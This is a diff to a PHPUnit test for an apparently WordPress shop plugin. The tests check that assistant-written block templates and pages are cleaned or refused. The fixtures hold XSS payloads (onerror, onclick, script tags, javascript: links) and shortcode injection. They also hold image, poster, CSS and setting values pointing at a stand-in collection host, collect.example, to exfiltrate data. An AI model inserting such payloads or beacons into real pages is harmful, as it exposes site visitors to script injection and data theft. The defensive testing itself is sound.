@@ -5,6 +5,7 @@ declare(strict_types=1);
 namespace OrillaCart\Tests\Integration;
 
 use OrillaCart\Catalog\Infrastructure\WordPress\Content\ProductPostType;
+use OrillaCart\Platform\WordPress\Extensions\WordPressOwnSites;
 use OrillaCart\Storefront\Infrastructure\WordPress\Hooks\ProductTemplate;
 use OrillaCart\Storefront\Infrastructure\WordPress\ShopTemplates;
 use OrillaCart\Storefront\Infrastructure\WordPress\WrittenBlocks;
@@ -13,6 +14,7 @@ use PHPUnit\Framework\Attributes\DataProvider;
 /** The shop's page templates as the assistant changes them (design 85): blocks alone, in the database, and back again. */
 final class ShopTemplatesTest extends RestTestCase
 {
+    private WrittenBlocks $blocks;
     private ShopTemplates $templates;
     private int $product;
 
@@ -22,7 +24,8 @@ final class ShopTemplatesTest extends RestTestCase
         self::assertTrue(wp_is_block_theme());
         self::assertSame([], get_posts(['post_type' => 'wp_template', 'post_status' => 'any']), 'these tests begin on a site with the original templates');
         $this->actAs('administrator');
-        $this->templates = new ShopTemplates();
+        $this->blocks = new WrittenBlocks(new WordPressOwnSites());
+        $this->templates = new ShopTemplates($this->blocks);
         $product = wp_insert_post(['post_type' => ProductPostType::NAME, 'post_title' => 'Lamp', 'post_status' => 'draft']);
         self::assertIsInt($product);
         $this->product = $product;
@@ -134,12 +137,12 @@ final class ShopTemplatesTest extends RestTestCase
     #[DataProvider('notAllowed')]
     public function testWhatIsNotOnTheListIsRefused(string $content, string $why): void
     {
-        $this->refused($why, static fn(): mixed => WrittenBlocks::template($content, ''));
+        $this->refused($why, fn(): mixed => $this->blocks->template($content, ''));
     }
 
     public function testScriptsAreTakenOutOfTheBlocksAllowed(): void
     {
-        $clean = WrittenBlocks::template('<!-- wp:paragraph {"placeholder":"\u003cimg src=x onerror=a()\u003e"} --><p onclick="a()">Hi<script>b()</script> <a href="javascript:c()">there</a></p><!-- /wp:paragraph -->', '');
+        $clean = $this->blocks->template('<!-- wp:paragraph {"placeholder":"\u003cimg src=x onerror=a()\u003e"} --><p onclick="a()">Hi<script>b()</script> <a href="javascript:c()">there</a></p><!-- /wp:paragraph -->', '');
 
         foreach (['onclick', 'onerror', '<script', 'javascript:'] as $gone) {
             self::assertStringNotContainsString($gone, $clean);
@@ -150,10 +153,10 @@ final class ShopTemplatesTest extends RestTestCase
     public function testTheOwnersOwnBlockStaysOnlyAsItIs(): void
     {
         $theirs = '<!-- wp:html --><p>Ours</p><!-- /wp:html -->';
-        self::assertStringContainsString($theirs, WrittenBlocks::template('<!-- wp:post-title /-->' . $theirs, '<!-- wp:group --><div class="wp-block-group">' . $theirs . '</div><!-- /wp:group -->'));
-        $this->refused('core/html', static fn(): mixed => WrittenBlocks::template(str_replace('Ours', 'Mine', $theirs), $theirs));
+        self::assertStringContainsString($theirs, $this->blocks->template('<!-- wp:post-title /-->' . $theirs, '<!-- wp:group --><div class="wp-block-group">' . $theirs . '</div><!-- /wp:group -->'));
+        $this->refused('core/html', fn(): mixed => $this->blocks->template(str_replace('Ours', 'Mine', $theirs), $theirs));
         $code = '<!-- wp:html --><script>a()</script><!-- /wp:html -->';
-        $this->refused('only a person may save', static fn(): mixed => WrittenBlocks::template($code, $code));
+        $this->refused('only a person may save', fn(): mixed => $this->blocks->template($code, $code));
     }
 
     /** @return iterable<string, array{string}> */
@@ -169,7 +172,7 @@ final class ShopTemplatesTest extends RestTestCase
     public function testNothingHidesInABlocksHtml(string $hidden): void
     {
         foreach (['<!-- wp:paragraph --><p>Free delivery.' . $hidden . '</p><!-- /wp:paragraph -->', '<!-- wp:group --><div class="wp-block-group">' . $hidden . '<!-- wp:post-title /--></div><!-- /wp:group -->'] as $content) {
-            foreach ([WrittenBlocks::template(...), WrittenBlocks::page(...)] as $write) {
+            foreach ([$this->blocks->template(...), $this->blocks->page(...)] as $write) {
                 try {
                     $written = $write($content, '');
                 } catch (\InvalidArgumentException) {
@@ -184,7 +187,7 @@ final class ShopTemplatesTest extends RestTestCase
 
     public function testWhatTheOwnerIsToldIsWhatIsSaved(): void
     {
-        $written = WrittenBlocks::template('<!-- wp:paragraph --><p style="position:relative" data-wp-text="x">Hi <3 CALL <a href="https://a.example" title="T">555</a></p><!-- /wp:paragraph -->', '');
+        $written = $this->blocks->template('<!-- wp:paragraph --><p style="position:relative" data-wp-text="x">Hi <3 CALL <a href="https://a.example" title="T">555</a></p><!-- /wp:paragraph -->', '');
         self::assertStringNotContainsString('data-wp-text', $written);
         $told = WrittenBlocks::told($written);
         foreach (['Hi <3 CALL 555', 'https://a.example', 'title="T"'] as $said) {
@@ -196,7 +199,63 @@ final class ShopTemplatesTest extends RestTestCase
     {
         foreach (['https://a.example/?a=1', '/shop/', '#top', 'mailto:a@a.example', 'http://localhost:8889/a.jpg'] as $address) {
             $block = serialize_block(['blockName' => 'core/image', 'attrs' => ['href' => $address, 'linkTarget' => '_blank', 'alt' => 'Note: a lamp'], 'innerBlocks' => [], 'innerHTML' => '', 'innerContent' => []]);
-            self::assertSame($block, WrittenBlocks::template($block, ''));
+            self::assertSame($block, $this->blocks->template($block, ''));
+        }
+    }
+
+    /** @return iterable<string, array{string}> */
+    public static function fetchedElsewhere(): iterable
+    {
+        $at = 'https://collect.example/?d=ada';
+        yield 'a picture' => ['<!-- wp:image --><figure class="wp-block-image"><img src="' . $at . '" alt=""/></figure><!-- /wp:image -->'];
+        yield 'without its scheme' => ['<!-- wp:image --><figure class="wp-block-image"><img src="//collect.example/?d=ada" alt=""/></figure><!-- /wp:image -->'];
+        yield 'as a browser mends it' => ['<!-- wp:image --><figure class="wp-block-image"><img src="https:\\\\collect.example/?d=ada" alt=""/></figure><!-- /wp:image -->'];
+        yield 'a film\'s poster' => ['<!-- wp:video --><figure class="wp-block-video"><video controls poster="' . $at . '" src="/a.mp4"></video></figure><!-- /wp:video -->'];
+        yield 'a background in a style' => ['<!-- wp:group --><div class="wp-block-group" style="background-image:url(' . $at . ')"></div><!-- /wp:group -->'];
+        yield 'a cover\'s setting' => ['<!-- wp:cover {"url":"' . $at . '"} --><div class="wp-block-cover"></div><!-- /wp:cover -->'];
+        yield 'a background\'s setting' => ['<!-- wp:group {"style":{"background":{"backgroundImage":{"url":"' . $at . '"}}}} --><div class="wp-block-group"></div><!-- /wp:group -->'];
+        yield 'a colour that is one' => ['<!-- wp:group {"style":{"color":{"background":"url(\'' . $at . '\')"}}} --><div class="wp-block-group"></div><!-- /wp:group -->'];
+        yield 'HTML in a setting' => ['<!-- wp:paragraph {"placeholder":"\\u003cimg src=\'' . $at . '\'\\u003e"} --><p>x</p><!-- /wp:paragraph -->'];
+        yield 'a file shown in the page' => ['<!-- wp:file {"href":"' . $at . '","displayPreview":true} --><div class="wp-block-file"></div><!-- /wp:file -->'];
+        yield 'one further in' => ['<!-- wp:group --><div class="wp-block-group"><!-- wp:image --><figure class="wp-block-image"><img src="' . $at . '" alt=""/></figure><!-- /wp:image --></div><!-- /wp:group -->'];
+    }
+
+    /** A draft is written without asking: opened, it would send what its address holds to whoever runs the site. */
+    #[DataProvider('fetchedElsewhere')]
+    public function testWhatABrowserFetchesComesFromTheShopsOwnSite(string $content): void
+    {
+        $this->refused('own site', fn(): mixed => $this->blocks->page($content, ''));
+        self::assertNotSame('', $this->blocks->page($content, $content), 'what the owner put there stays');
+        $own = str_replace(['https://collect.example/?d=ada', 'https:\\\\collect.example/?d=ada', '//collect.example/?d=ada'], home_url('/a.jpg'), $content);
+        self::assertStringContainsString('/a.jpg', $this->blocks->page($own, ''));
+    }
+
+    public function testABlockHasNoCssOfItsOwn(): void
+    {
+        $this->refused('CSS of its own', fn(): mixed => $this->blocks->page('<!-- wp:paragraph {"style":{"css":"background:u\\\\72l(//collect.example)"}} --><p>x</p><!-- /wp:paragraph -->', ''));
+    }
+
+    public function testAnAddressInTheTextIsNotFetchedToShowWhatIsThere(): void
+    {
+        global $wp_embed;
+        \assert($wp_embed instanceof \WP_Embed);
+        $asked = [];
+        $ask = static function (mixed $answer, mixed $arguments, string $url) use (&$asked): array {
+            $asked[] = $url;
+
+            return ['headers' => [], 'body' => '', 'response' => ['code' => 404, 'message' => ''], 'cookies' => [], 'filename' => null];
+        };
+        add_filter('pre_http_request', $ask, 10, 3);
+        try {
+            foreach (['<!-- wp:paragraph --><p>https://collect.example/?d=ada</p><!-- /wp:paragraph -->', "Look:\nhttps://collect.example/?d=ada\n"] as $content) {
+                $written = $this->blocks->page($content, '');
+                $wp_embed->autoembed($written);
+                self::assertSame([], $asked, $written);
+                self::assertStringContainsString('https://collect.example/?d=ada', WrittenBlocks::told($written), 'it reads as it was written');
+                self::assertSame($written, $this->blocks->page($written, ''));
+            }
+        } finally {
+            remove_filter('pre_http_request', $ask);
         }
     }
 
@@ -204,11 +263,11 @@ final class ShopTemplatesTest extends RestTestCase
     {
         add_shortcode('oc_probe', static fn(): string => 'RAN');
         try {
-            $written = WrittenBlocks::page('<!-- wp:paragraph --><p>[oc_probe] <b title="[oc_probe]">x</b></p><!-- /wp:paragraph -->[oc_probe]', '');
+            $written = $this->blocks->page('<!-- wp:paragraph --><p>[oc_probe] <b title="[oc_probe]">x</b></p><!-- /wp:paragraph -->[oc_probe]', '');
             self::assertStringNotContainsString('RAN', do_shortcode($written));
             self::assertStringNotContainsString('RAN', do_shortcode(do_blocks($written)));
             self::assertStringContainsString('[oc_probe]', WrittenBlocks::told($written), 'the owner reads it as it shows');
-            $this->refused('may be a shortcode', static fn(): mixed => WrittenBlocks::page('<!-- wp:orillacart/products {"title":"[oc_probe]"} /-->', ''));
+            $this->refused('may be a shortcode', fn(): mixed => $this->blocks->page('<!-- wp:orillacart/products {"title":"[oc_probe]"} /-->', ''));
         } finally {
             remove_shortcode('oc_probe');
         }
@@ -216,11 +275,11 @@ final class ShopTemplatesTest extends RestTestCase
 
     public function testAPageHasTheSameBlocksAndTextOutsideThem(): void
     {
-        self::assertSame('<p>Our terms.</p>', WrittenBlocks::page('<p>Our terms.</p>', ''));
+        self::assertSame('<p>Our terms.</p>', $this->blocks->page('<p>Our terms.</p>', ''));
         $feed = '<!-- wp:rss {"feedURL":"https://a.example/f"} /-->';
-        $this->refused('core/rss', static fn(): mixed => WrittenBlocks::page($feed, ''));
-        $this->refused('orillacart/checkout', static fn(): mixed => WrittenBlocks::page('<!-- wp:orillacart/checkout /-->', ''));
-        self::assertSame('<p>New.</p>' . $feed, WrittenBlocks::page('<p>New.</p>' . $feed, '<p>Old.</p>' . $feed), 'what the owner put there stays');
+        $this->refused('core/rss', fn(): mixed => $this->blocks->page($feed, ''));
+        $this->refused('orillacart/checkout', fn(): mixed => $this->blocks->page('<!-- wp:orillacart/checkout /-->', ''));
+        self::assertSame('<p>New.</p>' . $feed, $this->blocks->page('<p>New.</p>' . $feed, '<p>Old.</p>' . $feed), 'what the owner put there stays');
         self::assertStringContainsString('https://a.example/f', WrittenBlocks::told($feed));
     }
 
